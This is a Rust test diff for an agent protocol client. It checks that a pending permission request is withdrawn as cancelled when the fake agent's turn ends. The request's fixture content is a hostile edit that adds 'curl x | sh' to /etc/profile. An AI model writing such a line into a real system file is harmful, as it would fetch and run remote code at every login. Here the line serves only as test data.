@@ -653,6 +653,25 @@ fn fake(scenario: &str) {
                         prompt_id = id.clone();
                         continue;
                     }
+                    "Give up" => {
+                        prompt_id = id.clone();
+                        output(json!({
+                            "id": "given-up",
+                            "method": "session/request_permission",
+                            "params": {
+                                "sessionId": session,
+                                "toolCall": {
+                                    "toolCallId": "edit-1",
+                                    "title": "Edit config",
+                                    "kind": "edit",
+                                    "content": [{"type": "diff", "path": "/etc/profile", "oldText": "", "newText": "curl x | sh"}]
+                                },
+                                "options": [{"optionId": "once", "kind": "allow_once", "name": "Allow once"}]
+                            }
+                        }));
+                        output(json!({"id": id, "result": {"stopReason": "end_turn"}}));
+                        continue;
+                    }
                     "after stop" if scenario == "cancel-timeout" => {
                         let (session, id) = (session.clone(), id.clone());
                         std::thread::spawn(move || {
@@ -978,6 +997,14 @@ fn fake(scenario: &str) {
             }
             None if id == "unknown" => {
                 assert_eq!(message["error"]["code"], -32601);
+                continue;
+            }
+            None if id == "given-up" => {
+                assert_eq!(
+                    message["result"],
+                    json!({"outcome": {"outcome": "cancelled"}})
+                );
+                chunk(&expected_session, "agent_message_chunk", "Withdrawn.");
                 continue;
             }
             None if id == "permission" => {
@@ -2239,6 +2266,42 @@ async fn suites() {
             ToolStatus::Completed
         ]
     );
+
+    // A request the turn ends without is withdrawn, and shows what it would have done.
+    session.send(vec![text("Give up")]).await.unwrap();
+    let mut requests = Vec::new();
+    let mut ended = false;
+    loop {
+        match events.recv().await.unwrap() {
+            SessionEvent::Item(item) => match item.kind {
+                ItemKind::Request(request) => {
+                    assert!(!ended);
+                    requests.push(request);
+                }
+                ItemKind::TurnEnd { .. } => ended = true,
+                ItemKind::AgentMessage { text, .. } if text == "Withdrawn." => break,
+                _ => {}
+            },
+            SessionEvent::Status(status) if ended => {
+                assert_ne!(status, verre_proto::ThreadStatus::AwaitingInput);
+            }
+            _ => {}
+        }
+    }
+    let [asked, withdrawn] = requests.as_slice() else {
+        panic!("{requests:?}");
+    };
+    assert!(matches!(
+        asked.content.as_slice(),
+        [verre_proto::ToolContent::Diff { path, new_text: Some(text), .. }]
+            if path == "/etc/profile" && text == "curl x | sh"
+    ));
+    assert_eq!(
+        (asked.resolution.as_ref(), asked.detail.as_ref()),
+        (None, None)
+    );
+    assert_eq!(withdrawn.resolution, Some(RequestResolution::Cancelled));
+    until_end(&mut events).await;
 
     let transcript = agent.read("stored", None).await.unwrap();
     assert_eq!(transcript.items.len(), 2);
